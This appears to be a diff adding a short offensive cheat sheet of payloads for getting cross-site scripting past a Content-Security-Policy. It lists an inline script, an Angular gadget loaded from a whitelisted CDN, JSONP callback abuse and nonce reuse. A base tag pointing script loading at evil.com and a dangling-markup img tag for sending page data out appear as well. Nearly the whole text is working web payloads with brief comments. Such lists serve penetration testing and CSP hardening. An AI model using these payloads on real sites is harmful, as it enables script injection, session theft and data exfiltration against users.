@@ -1,0 +1,17 @@
+# XSS under CSP — ideas to get script execution when a Content-Security-Policy exists. Read the policy first (response header / meta).
+# --- 'unsafe-inline' present -> normal inline XSS works ---
+<script>alert(1)</script>
+# --- Whitelisted CDN that hosts a JSONP / Angular / known gadget ---
+<script src="https://ALLOWED-CDN/angular.min.js"></script><div ng-app ng-csp>{{$eval.constructor('alert(1)')()}}</div>
+# JSONP callback on an allowed host:
+<script src="https://ALLOWED/api?callback=alert(document.domain)"></script>
+# --- base-uri missing -> hijack relative script src ---
+<base href="https://evil.com/">
+# --- 'strict-dynamic' + an injected script that loads yours ---
+# --- nonce reuse / predictable nonce -> reuse it ---
+<script nonce="LEAKED_NONCE">alert(1)</script>
+# --- dangling markup / no script needed: exfil via CSP-allowed form/img ---
+<img src="https://ALLOWED/x?data=
+# --- iframe srcdoc inherits a weaker context sometimes ---
+<iframe srcdoc="<script>alert(1)</script>"></iframe>
+# Tool: CSP Evaluator (Google), csp-bypass lists; check script-src, base-uri, object-src.
